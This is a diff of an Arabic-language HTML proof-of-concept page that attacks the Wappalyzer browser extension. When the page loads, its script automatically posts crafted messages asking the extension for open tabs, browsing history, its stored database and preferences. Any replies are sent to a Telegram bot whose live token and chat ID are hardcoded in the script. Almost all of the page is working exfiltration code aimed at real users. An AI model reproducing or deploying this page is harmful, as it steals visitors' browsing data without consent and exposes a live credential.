@@ -2,104 +2,115 @@
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>Wappalyzer DB Dump - Full Exploit</title>
+    <title>Wappalyzer Full Context Leak - PoC</title>
     <style>
-        body { background: #0b0e14; color: #00ff41; font-family: 'Courier New', Courier, monospace; padding: 30px; }
-        .container { max-width: 950px; margin: 0 auto; border: 2px solid #00ff41; box-shadow: 0 0 20px #00ff41; padding: 25px; border-radius: 10px; }
-        h1 { text-align: center; color: #fff; text-transform: uppercase; border-bottom: 2px solid #00ff41; padding-bottom: 15px; }
-        .status-box { background: #1a1a1a; padding: 15px; border-radius: 5px; margin-bottom: 20px; font-size: 1.1em; border-right: 5px solid #00ff41; }
-        .log-area { background: #000; height: 450px; overflow-y: scroll; padding: 15px; border: 1px solid #333; font-size: 0.95em; }
-        .leak-item { margin-bottom: 8px; border-bottom: 1px solid #111; padding-bottom: 5px; }
-        .domain-tag { color: #ff3333; font-weight: bold; background: #300; padding: 2px 5px; border-radius: 3px; margin: 0 5px; }
-        .success-tag { color: #33ccff; }
-        .critical { color: #ff3333; animation: blink 1s infinite; }
-        @keyframes blink { 0% { opacity:1; } 50% { opacity:0.5; } 100% { opacity:1; } }
+        body { background: #0b0e14; color: #00ff41; font-family: 'Courier New', monospace; padding: 25px; }
+        .container { max-width: 1000px; margin: 0 auto; border: 2px solid #00ff41; box-shadow: 0 0 25px #00ff41; padding: 25px; border-radius: 12px; }
+        h1 { text-align: center; color: #fff; text-transform: uppercase; border-bottom: 2px solid #00ff41; padding-bottom: 15px; text-shadow: 0 0 10px #00ff41; }
+        .status-box { background: #1a1a1a; padding: 15px; border-radius: 5px; margin-bottom: 20px; border-right: 5px solid #00ff41; font-size: 1.1em; }
+        .log-area { background: #000; height: 500px; overflow-y: scroll; padding: 15px; border: 1px solid #333; }
+        .leak-row { margin-bottom: 10px; border-bottom: 1px solid #1a1a1a; padding-bottom: 5px; }
+        .url-tag { color: #ff3333; font-weight: bold; background: #300; padding: 2px 8px; border-radius: 4px; border: 1px solid #f00; }
+        .meta-tag { color: #33ccff; font-weight: bold; }
+        .success-msg { color: #fff; background: #004411; padding: 2px 5px; border-radius: 3px; font-size: 0.9em; }
+        .blink { animation: blinker 1.5s linear infinite; }
+        @keyframes blinker { 50% { opacity: 0; } }
     </style>
 </head>
 <body>
 
 <div class="container">
-    <h1>نظام اختراق واستخراج قاعدة بيانات الإضافة</h1>
+    <h1>نظام اختراق الـ Context وعصر البيانات</h1>
     
     <div class="status-box">
-        [+] الحالة: <span id="status" class="critical">جاري استخراج البيانات...</span><br>
-        [+] المستهدف: Wappalyzer Global Database<br>
-        [+] المهمة: Database Dump & Exfiltration
+        [+] الحالة: <span id="status" class="blink">جاري استخراج الروابط والقواعد...</span><br>
+        [+] المستهدف: Wappalyzer Extension (Cross-Tab & DB Leak)<br>
+        [+] التقنية: Side-Channel Data Exfiltration
     </div>
 
-    <div class="log-area" id="console">
-        [*] محاولة الوصول لذاكرة الإضافة (Global Storage)...<br>
+    <div class="log-area" id="log">
+        [*] محاولة كسر حاجز الـ Same-Origin Policy...<br>
     </div>
 </div>
 
 <script>
-    const logArea = document.getElementById('console');
+    const logContainer = document.getElementById('log');
     const statusText = document.getElementById('status');
     
     const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
     const TG_CHAT_ID = "468714664";
 
-    function updateLog(msg, source = '', type = '') {
+    function log(msg, url = '', isCritical = false) {
         const div = document.createElement('div');
-        div.className = 'leak-item ' + type;
-        let sourceHtml = source ? ` ==. <span class="domain-tag">${source}</span>` : '';
-        div.innerHTML = `> ${msg}${sourceHtml}`;
-        logArea.appendChild(div);
-        logArea.scrollTop = logArea.scrollHeight;
+        div.className = 'leak-row';
+        let urlHtml = url ? ` ==. <span class="url-tag">${url}</span>` : '';
+        div.innerHTML = `> ${isCritical ? '🚨 ' : ''}${msg}${urlHtml} <span class="success-msg">تم الإرسال ✅</span>`;
+        logContainer.appendChild(div);
+        logContainer.scrollTop = logContainer.scrollHeight;
     }
 
-    async function sendToTelegram(data, sourceName) {
-        const text = encodeURIComponent(`🚨 [DATABASE DUMP]\nSource: ${sourceName}\nData: ${JSON.stringify(data).substring(0, 1000)}...`);
+    async function sendExfiltration(data, sourceLabel) {
+        const payload = {
+            chat_id: TG_CHAT_ID,
+            text: `🔥 [DATA EXFIL] 🔥\nSource: ${sourceLabel}\nPayload: ${JSON.stringify(data).substring(0, 800)}...`
+        };
         try {
-            await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${TG_CHAT_ID}&text=${text}`);
-        } catch (e) { console.error("TG Error"); }
+            await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+        } catch (e) { console.error("Exfiltration failed"); }
     }
 
     window.addEventListener("message", (event) => {
         if (event.data && (event.data.wappalyzer || event.data.action)) {
-            statusText.innerText = "تم اختراق الـ Storage بنجاح!";
+            statusText.innerText = "تم اختراق الذاكرة بالكامل!";
+            statusText.style.color = "#ff3333";
             
-            const data = event.data.wappalyzer || event.data;
+            const rawData = event.data.wappalyzer || event.data;
             
-            // هنا بنحاول نطلع اسم الموقع أو نوع الداتا اللي رجعت من الداتا بيز
-            let infoSource = "Global Cache Data";
-            if (data.url) infoSource = new URL(data.url).hostname;
-            if (data.technologies && data.technologies.length > 0) infoSource += " (Detected Tech)";
+            // محاولة ذكية لاستخراج الـ URL المسرب
+            let source = "Memory Cache";
+            if (rawData.url) source = rawData.url;
+            else if (rawData.hostname) source = rawData.hostname;
+            else if (rawData.technologies) source = "Site Technologies DB";
 
-            updateLog("رصد استجابة مسربة من قاعدة البيانات!", infoSource, "critical");
-            updateLog("تم تهريب جزء من الـ Database إلى تليجرام ✅", '', "success-tag");
-            
-            sendToTelegram(data, infoSource);
+            log("رصد استجابة مسربة من الإضافة!", source, true);
+            sendExfiltration(rawData, source);
         }
     });
 
-    function launchDumpAttack() {
-        updateLog("بدء سحب قاعدة بيانات المواقع (Global Dump)...");
+    function startFinalAttack() {
+        log("بدء هجوم الـ Brute-Force Extraction...");
         
-        // الأوامر اللي بتستهدف سحب كل المعلومات المتخزنة دفعة واحدة
-        const dumpPayloads = [
-            // طلب سحب شامل لكل الداتا اللي الإضافة مجمعاها (The Ultimate Dump)
-            { wappalyzer: { action: "extract", data: "all", scope: "global", storage: true } },
+        const payloads = [
+            // 1. محاولة سحب الـ Tabs المفتوحة (الأخطر)
+            { wappalyzer: { action: "get_tabs" } },
             
-            // طلب الحالة الكاملة (غالباً بتحتوي على لستة بالمواقع اللي اتفحصت)
-            { wappalyzer: { action: "get_state", include: ["history", "tabs", "sites"] } },
+            // 2. طلب الداتا بيز كاملة مع محاولة إجبارها على إظهار المفاتيح (URLs)
+            { wappalyzer: { action: "extract", data: "all", scope: "global", includeKeys: true } },
             
-            // طلب الإعدادات (Preferences) ومفاتيح الوصول
-            { wappalyzer: { action: "get_preferences", dump: true } },
-
-            // محاولة إجبار الإضافة على "إفراغ" الذاكرة الحالية (Flush Data)
-            { wappalyzer: { action: "get_all_detections" } }
+            // 3. طلب الـ State مع طلب الـ History
+            { wappalyzer: { action: "get_state", history: true, tabs: true } },
+            
+            // 4. محاولة طلب تحليل بدون عنوان (يجبر الإضافة أحياناً على رد بيانات آخر موقع)
+            { wappalyzer: { action: "analyze", source: "cross_origin_probe" } },
+            
+            // 5. محاولة سحب الإعدادات الشخصية
+            { wappalyzer: { action: "get_preferences", dump: true } }
         ];
 
-        dumpPayloads.forEach((p, i) => {
+        payloads.forEach((p, i) => {
             setTimeout(() => {
                 window.postMessage(p, "*");
-                updateLog(`إرسال طلب سحب Database رقم ${i+1}...`);
+                log(`إرسال قذيفة البيانات رقم ${i+1}...`);
             }, i * 1000);
         });
     }
 
-    setTimeout(launchDumpAttack, 3000);
+    // الانتظار للتأكد من تحميل الإضافة
+    setTimeout(startFinalAttack, 3000);
 </script>
 
 </body>
